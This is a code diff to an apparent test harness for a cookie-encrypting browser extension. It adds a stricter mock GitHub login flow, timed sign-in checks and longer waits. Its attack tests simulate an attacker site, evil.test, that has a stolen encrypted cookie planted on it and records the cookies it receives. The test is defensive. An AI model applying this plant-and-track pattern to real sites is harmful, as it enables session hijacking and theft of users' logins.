@@ -29,6 +29,52 @@ execFileSync("openssl", [
 
 let lastTracked = null;
 
+// Stricter GitHub model: the session cookie (_gh_sess) changes on EVERY
+// response, the login form's CSRF token is bound to the session, any request
+// with a missing session or a duplicated cookie name gets GitHub's "What‽"
+// page, and the page fires background requests right after it loads.
+let gh2Seq = 0;
+function githubStrict(req, res, url) {
+  const raw = (req.headers.cookie || "").split(/; */).filter(Boolean);
+  const names = raw.map((p) => p.slice(0, p.indexOf("=")));
+  const dupes = names.filter((n, i) => names.indexOf(n) !== i);
+  const ck = {};
+  for (const p of raw) { const k = p.slice(0, p.indexOf("=")); if (!(k in ck)) ck[k] = p.slice(p.indexOf("=") + 1); }
+  const sid = (ck._gh_sess || "").split(".")[0] || `sid${++gh2Seq}`;
+  // Rotate on every response, like GitHub's cookie-store session.
+  const out = [`_gh_sess=${sid}.${++gh2Seq}x${"s".repeat(40)}; Path=/; Secure; HttpOnly; SameSite=Lax`];
+  const html = (code, b) => { res.statusCode = code; res.setHeader("Set-Cookie", out); res.setHeader("content-type", "text/html"); res.end(b); };
+  if (dupes.length) return html(422, `What? duplicate cookies: ${dupes.join(",")}`);
+  if (url.pathname === "/login") {
+    return html(200, `<form method="post" action="/session"><input type="hidden" name="t" value="${sid}">
+      <button id="go">Sign in</button></form>
+      <script>for (let i = 0; i < 5; i++) setTimeout(() => fetch("/stats?" + i, { method: "POST" }), i * 40);</script>`);
+  }
+  if (url.pathname === "/stats") return html(200, "ok");
+  if (url.pathname === "/logout") {
+    out.push("user_session=; Path=/; Secure; HttpOnly; Max-Age=0");
+    return html(200, "signed out");
+  }
+  if (url.pathname === "/session" && req.method === "POST") {
+    let body = "";
+    req.on("data", (d) => (body += d));
+    req.on("end", () => {
+      const token = new URLSearchParams(body).get("t");
+      if (!ck._gh_sess || token !== sid) return html(422, `What? csrf (token ${token}, session ${sid})`);
+      out.push(`user_session=US-${sid}-${"u".repeat(30)}; Path=/; Secure; HttpOnly; SameSite=Lax; Max-Age=3600`);
+      res.statusCode = 302;
+      res.setHeader("Location", "/dashboard");
+      res.setHeader("Set-Cookie", out);
+      res.end();
+    });
+    return;
+  }
+  if (url.pathname === "/dashboard") {
+    return html(200, ck.user_session?.startsWith(`US-${sid}-`) ? "DASHBOARD" : "SIGNED OUT");
+  }
+  html(404, "404");
+}
+
 // A login flow shaped like GitHub's: a pre-login session cookie, a POST that
 // rotates it and sets several new HttpOnly cookies (one __Host- prefixed,
 // SameSite=Strict), then an immediate redirect to a page that 404s unless the
@@ -41,8 +87,8 @@ function githubLike(req, res, url) {
     if (!(k in ck)) ck[k] = p.slice(p.indexOf("=") + 1);
   }
   const html = (b) => { res.setHeader("content-type", "text/html"); res.end(b); };
-  const authed = ck._gh_sess === "authed-sess" && ck.user_session === "USER-SESSION" &&
-    ck["__Host-user_session_same_site"] === "USER-SESSION";
+  const authed = ck._gh_sess === "authed-sess" && ck.user_session === "USER-SESSION-0123456789" &&
+    ck["__Host-user_session_same_site"] === "USER-SESSION-0123456789";
   if (url.pathname === "/login") {
     res.setHeader("Set-Cookie", [
       "_gh_sess=anon-sess; Path=/; Secure; HttpOnly; SameSite=Lax",
@@ -56,8 +102,8 @@ function githubLike(req, res, url) {
     res.setHeader("Location", "/sessions/two-factor");
     res.setHeader("Set-Cookie", [
       "_gh_sess=authed-sess; Path=/; Secure; HttpOnly; SameSite=Lax",
-      "user_session=USER-SESSION; Path=/; Secure; HttpOnly; SameSite=Lax; Max-Age=3600",
-      "__Host-user_session_same_site=USER-SESSION; Path=/; Secure; HttpOnly; SameSite=Strict; Max-Age=3600",
+      "user_session=USER-SESSION-0123456789; Path=/; Secure; HttpOnly; SameSite=Lax; Max-Age=3600",
+      "__Host-user_session_same_site=USER-SESSION-0123456789; Path=/; Secure; HttpOnly; SameSite=Strict; Max-Age=3600",
       "logged_in=yes; Path=/; Domain=gh.test; Secure; HttpOnly; SameSite=Lax; Max-Age=3600",
     ]);
     return res.end();
@@ -76,7 +122,7 @@ function githubLike(req, res, url) {
     return html(`<form method="post"><button id="go">Verify</button></form>`);
   }
   if (url.pathname === "/lax") {
-    return html(ck.user_session === "USER-SESSION" && ck._gh_sess === "authed-sess" ? "LAX OK" : "SIGNED OUT");
+    return html(ck.user_session === "USER-SESSION-0123456789" && ck._gh_sess === "authed-sess" ? "LAX OK" : "SIGNED OUT");
   }
   if (url.pathname === "/") {
     return html(authed && ck.logged_in === "yes" ? "DASHBOARD" : `SIGNED OUT (${req.headers.cookie || ""})`);
@@ -89,6 +135,7 @@ const server = https.createServer(
   (req, res) => {
     const url = new URL(req.url, `https://${req.headers.host}`);
     if (url.hostname === "gh.test") return githubLike(req, res, url);
+    if (url.hostname === "gh2.test") return githubStrict(req, res, url);
     if (url.pathname === "/track") {
       lastTracked = req.headers.cookie || "";
       // A public, non-credentialed CORS endpoint: any site may read the
@@ -164,7 +211,7 @@ try {
   };
 
   await page.goto("https://cookiejar.test/login");
-  await sleep(800); // cookies.onChanged -> encrypt -> rebuild rules
+  await sleep(2000); // cookies.onChanged -> encrypt -> rebuild rules
 
   const cdp = await page.createCDPSession();
   const { cookies } = await cdp.send("Storage.getCookies");
@@ -229,7 +276,7 @@ try {
   // GitHub-style login: cookies rotate and a redirect follows at once.
   {
     await page.goto("https://gh.test/login");
-    await sleep(800); // the pre-login session cookie gets locked
+    await sleep(2000); // the pre-login session cookie gets locked
     await Promise.all([page.waitForNavigation(), page.click("#go")]);
     const step1 = await page.evaluate(() => document.body.innerText);
     console.log("after sign-in POST:", step1.slice(0, 200));
@@ -238,7 +285,7 @@ try {
     await Promise.all([page.waitForNavigation(), page.click("#go")]).catch(() => {});
     const step2 = await page.evaluate(() => document.body.innerText);
     check("signed in after the 2FA redirect", () => assert.equal(step2, "DASHBOARD"));
-    await sleep(800);
+    await sleep(2000);
     const { cookies: ghJar } = await cdp.send("Storage.getCookies");
     const us = ghJar.find((c) => c.name === "__cj__user_session" && c.domain === "gh.test");
     check("new session cookie is locked after login", () => assert.match(us?.value ?? "", /^cl2\./));
@@ -257,6 +304,18 @@ try {
     check("typed URL still signed in (Lax session cookie)", () => assert.equal(typed, "LAX OK"));
   }
 
+  // Stricter GitHub model, submitting at different moments after load.
+  for (const wait of [0, 150, 600, 2500]) {
+    await page.goto("https://gh2.test/logout");
+    await page.goto("https://gh2.test/login");
+    await sleep(wait);
+    await Promise.all([page.waitForNavigation(), page.click("#go")]);
+    const t = await page.evaluate(() => document.body.innerText);
+    console.log(`gh2 sign-in after ${wait} ms:`, t.slice(0, 120));
+    check(`sign-in with a session cookie that changes on every response (submit after ${wait} ms)`,
+      () => assert.equal(t, "DASHBOARD"));
+  }
+
   // --- attacks ---------------------------------------------------------
   // 1. Decryption oracle: an attacker who stole the encrypted jar plants the
   //    stolen value as a cookie on their own site. The extension must not
@@ -266,7 +325,7 @@ try {
     const stolen = jar.find((c) => c.name === "__cj__sid").value;
     await page.goto(`https://evil.test/plant?n=sid&v=${encodeURIComponent(stolen)}`);
     await page.goto(`https://evil.test/plant?n=__cj__sid&v=${encodeURIComponent(stolen)}`);
-    await sleep(800);
+    await sleep(2000);
     lastTracked = null;
     await page.goto("https://evil.test/track");
     console.log("attacker site received:", lastTracked);
@@ -307,7 +366,7 @@ try {
 
   // Server rotates the session cookie.
   await page.goto("https://cookiejar.test/rotate");
-  await sleep(800);
+  await sleep(2000);
   const rotated = await echo("https://cookiejar.test/echo");
   check("rotated cookie reaches the site", () => assert.match(rotated, new RegExp(`sid=${SECRET}-v2(;|$)`)));
 
